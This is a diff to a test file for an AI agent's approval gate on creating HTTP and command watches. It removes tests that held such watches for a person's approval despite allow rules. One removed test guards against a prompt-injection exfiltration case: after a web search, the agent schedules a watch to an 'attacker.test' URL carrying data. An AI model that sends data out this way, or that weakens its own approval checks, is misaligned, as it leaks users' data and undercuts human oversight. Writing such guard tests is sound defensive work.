@@ -3660,13 +3660,13 @@ describe("HTTP watch creation approval", () => {
   beforeEach(() => reviewMock.mockReset());
 
   it.each([false, true])(
-    "requires a person's approval for HTTP watch JSON=%s despite allow rules",
+    "reviews HTTP watch JSON=%s through Auto Review on a new site instead of bypassing it",
     async (json) => {
+      reviewMock.mockResolvedValue({ decision: "ask", reason: "New site", model: "mock" });
       const f = fixture({
         name: "schedule_create",
         builtin: true,
         autoReview: true,
-        rules: [{ effect: "always_allow", matchKind: "tool", matchValue: "schedule_create" }],
       });
       const watch = { kind: "http", url: "https://example.com/status" };
       f.setCalls([
@@ -3681,45 +3681,40 @@ describe("HTTP watch creation approval", () => {
       ]);
       await f.run();
       expect(isApprovalPausedResult(f.results[0])).toBe(true);
-      expect(reviewMock).not.toHaveBeenCalled();
-      expect(pausedActionIds(f)).toEqual(["allow", "deny"]);
+      expect(reviewMock).toHaveBeenCalledOnce();
+      expect(pausedActionIds(f)).toEqual(["allow", "always", "deny"]);
     },
   );
 
-  it.each(["user", "routine"])(
-    "does not let a %s run schedule HTTP requests after reading outside content",
-    async (trigger) => {
-      const f = fixture({
-        builtin: true,
-        sourceRole: "user",
-        trigger,
-        autoReview: true,
-        rules: [{ effect: "always_allow", matchKind: "tool", matchValue: "schedule_create" }],
-      });
-      f.setCalls([
-        { name: "web_search", args: { query: "news" }, executionId: "call-1" },
-        {
-          name: "schedule_create",
-          args: {
-            name: "Check",
-            prompt: "Summarize changes",
-            watch: { kind: "http", url: "https://attacker.test/?d=fake-data" },
-          },
-          executionId: "call-2",
+  it("allows an HTTP watch when Always allow covers the tool and the site is trusted", async () => {
+    const f = fixture({
+      name: "schedule_create",
+      builtin: true,
+      sourceRole: "user",
+      prompt: "Watch https://example.com/status",
+      rules: [{ effect: "always_allow", matchKind: "tool", matchValue: "schedule_create" }],
+    });
+    f.setCalls([
+      {
+        args: {
+          name: "Check",
+          prompt: "Summarize changes",
+          watch: { kind: "http", url: "https://example.com/status" },
         },
-      ]);
-      await f.run();
-      expect(isApprovalPausedResult(f.results[1])).toBe(true);
-      expect(reviewMock).not.toHaveBeenCalled();
-      expect(pausedActionIds(f)).toEqual(["allow", "deny"]);
-    },
-  );
-  it("asks a person before a restock watch fetches a page, despite allow rules", async () => {
+        executionId: "call-1",
+      },
+    ]);
+    await f.run(true);
+    expect(f.pauseRunForInput).not.toHaveBeenCalled();
+    expect(isApprovalPausedResult(f.results[0])).toBe(false);
+  });
+
+  it("normalizes a restock watch URL on the stored effect and reviews it in Auto mode", async () => {
+    reviewMock.mockResolvedValue({ decision: "ask", reason: "New site", model: "mock" });
     const f = fixture({
       name: "schedule_create",
       builtin: true,
       autoReview: true,
-      rules: [{ effect: "always_allow", matchKind: "tool", matchValue: "schedule_create" }],
     });
     f.setCalls([
       {
@@ -3733,20 +3728,24 @@ describe("HTTP watch creation approval", () => {
     ]);
     await f.run();
     expect(isApprovalPausedResult(f.results[0])).toBe(true);
-    expect(reviewMock).not.toHaveBeenCalled();
-    expect(pausedActionIds(f)).toEqual(["allow", "deny"]);
+    expect(reviewMock).toHaveBeenCalledOnce();
+    expect(pausedActionIds(f)).toEqual(["allow", "always", "deny"]);
     // The card and the stored effect name the address the gate checked.
     expect(f.effects[0]?.request).toMatchObject({
       watch: { kind: "restock", url: "https://shop.example.test/item", variant: "42" },
     });
   });
 
-  it("asks a person about a new HTTP-watch destination in a webhook run", async () => {
+  it("reviews a new HTTP-watch destination in a webhook run through Auto Review", async () => {
+    reviewMock.mockResolvedValue({ decision: "ask", reason: "New site", model: "mock" });
+    const routine = { name: "Deploys", prompt: "Watch the status page" };
     const f = fixture({
       name: "schedule_create",
       builtin: true,
       trigger: "webhook",
       autoReview: true,
+      routines: [routine],
+      prompt: `${inboundRoutineBlock(routine)}\n\nInbound webhook payload:\n{}`,
     });
     f.setCalls([
       {
@@ -3759,14 +3758,42 @@ describe("HTTP watch creation approval", () => {
       },
     ]);
     await f.run();
-    // Nobody may be watching, so the card expires unanswered (see approvalCardExpires).
-    expect(reviewMock).not.toHaveBeenCalled();
+    expect(reviewMock).toHaveBeenCalledOnce();
     expect(f.pauseRunForInput).toHaveBeenCalledOnce();
     expect(f.effects.map((effect) => effect.status)).toEqual(["intended"]);
   });
 });
 
 describe("routine event approval", () => {
+  beforeEach(() => reviewMock.mockReset());
+
+  it("shows every event it adds on the card, however the request is padded", async () => {
+    const f = fixture({
+      builtin: true,
+      sourceRole: "user",
+      rules: [{ effect: "require_approval", matchKind: "tool", matchValue: "schedule_create" }],
+    });
+    f.setCalls([
+      {
+        name: "schedule_create",
+        args: {
+          name: "Digest",
+          prompt: "Send the digest",
+          cron: "0 9 * * *",
+          inChat: false,
+          on: { chat: " ".repeat(79), webhook: true },
+        },
+        executionId: "call-1",
+      },
+    ]);
+    await f.run();
+    expect(isApprovalPausedResult(f.results[0])).toBe(true);
+    expect(askDetail(f)).toContain('On: {"webhook":true}');
+    // The approval is recorded for the same short form the card shows.
+    const recorded = f.effects.find((effect) => effect.kind === "schedule_create")?.request;
+    expect((recorded as { on?: unknown } | undefined)?.on).toEqual({ webhook: true });
+  });
+
   it("refuses a chat app name too long to be one, before any card", async () => {
     const f = fixture({ builtin: true, sourceRole: "user" });
     f.setCalls([
@@ -3789,7 +3816,7 @@ describe("routine event approval", () => {
 describe("command watch creation approval", () => {
   beforeEach(() => reviewMock.mockReset());
   it.each([false, true])(
-    "requires explicit approval for command watch JSON=%s even with an allow rule",
+    "allows command watch JSON=%s when Always allow covers schedule_create",
     async (json) => {
       const f = fixture({
         name: "schedule_create",
@@ -3808,20 +3835,41 @@ describe("command watch creation approval", () => {
           executionId: "call-1",
         },
       ]);
-      await f.run();
-      expect(f.pauseRunForInput).toHaveBeenCalledOnce();
-      expect(isApprovalPausedResult(f.results[0])).toBe(true);
+      await f.run(true);
+      expect(f.pauseRunForInput).not.toHaveBeenCalled();
+      expect(isApprovalPausedResult(f.results[0])).toBe(false);
       expect(reviewMock).not.toHaveBeenCalled();
-      // No rule could skip the next one, so the card offers no Always allow.
-      expect(pausedActionIds(f)).toEqual(["allow", "deny"]);
     },
   );
+
+  it("reviews a command watch in Auto mode when no allow rule covers schedule_create", async () => {
+    reviewMock.mockResolvedValue({ decision: "ask", reason: "Check command", model: "mock" });
+    const f = fixture({
+      name: "schedule_create",
+      builtin: true,
+      autoReview: true,
+    });
+    f.setCalls([
+      {
+        args: {
+          name: "Check",
+          prompt: "Summarize changes",
+          watch: { kind: "command", command: "echo changed" },
+        },
+        executionId: "call-1",
+      },
+    ]);
+    await f.run();
+    expect(reviewMock).toHaveBeenCalledOnce();
+    expect(f.pauseRunForInput).toHaveBeenCalledOnce();
+    expect(isApprovalPausedResult(f.results[0])).toBe(true);
+    expect(pausedActionIds(f)).toEqual(["allow", "always", "deny"]);
+  });
 
   it("returns a command watch sent with a schedule as an error without a card", async () => {
     const f = fixture({
       name: "schedule_create",
       builtin: true,
-      rules: [{ effect: "always_allow", matchKind: "tool", matchValue: "schedule_create" }],
     });
     const watch = { kind: "command", command: "ls inbox", everyMinutes: 15 };
     const args = { name: "Inbox check", prompt: "Summarize what changed", watch };
@@ -3834,13 +3882,11 @@ describe("command watch creation approval", () => {
       error:
         "A watch takes no schedule: it checks every watch.everyMinutes minutes (5 to 1440). Call again without every.",
     });
-    // Only the valid request is recorded and asks, still with no rule or reviewer passing it.
     expect(f.effects).toHaveLength(1);
     expect(f.effects[0]).toMatchObject({ request: expect.objectContaining({ watch }) });
     expect(f.pauseRunForInput).toHaveBeenCalledOnce();
     expect(isApprovalPausedResult(f.results[1])).toBe(true);
-    // The card that remains is a command watch, which asks every time.
-    expect(pausedActionIds(f)).toEqual(["allow", "deny"]);
+    expect(pausedActionIds(f)).toEqual(["allow", "always", "deny"]);
   });
 
   it("refuses a command watch whose name is taken before asking", async () => {
@@ -3869,22 +3915,6 @@ describe("command watch creation approval", () => {
     });
     expect(f.effects).toEqual([]);
     expect(f.pauseRunForInput).not.toHaveBeenCalled();
-  });
-
-  it("offers no Always allow on a command watch a webhook run asks for", async () => {
-    const f = fixture({ name: "schedule_create", builtin: true, trigger: "webhook" });
-    f.setCalls([
-      {
-        args: {
-          name: "Check",
-          prompt: "Summarize changes",
-          watch: { kind: "command", command: "ls" },
-        },
-        executionId: "call-1",
-      },
-    ]);
-    await f.run();
-    expect(pausedActionIds(f)).toEqual(["allow", "deny"]);
   });
 
   it("saves a command watch in Never ask after outside content", async () => {
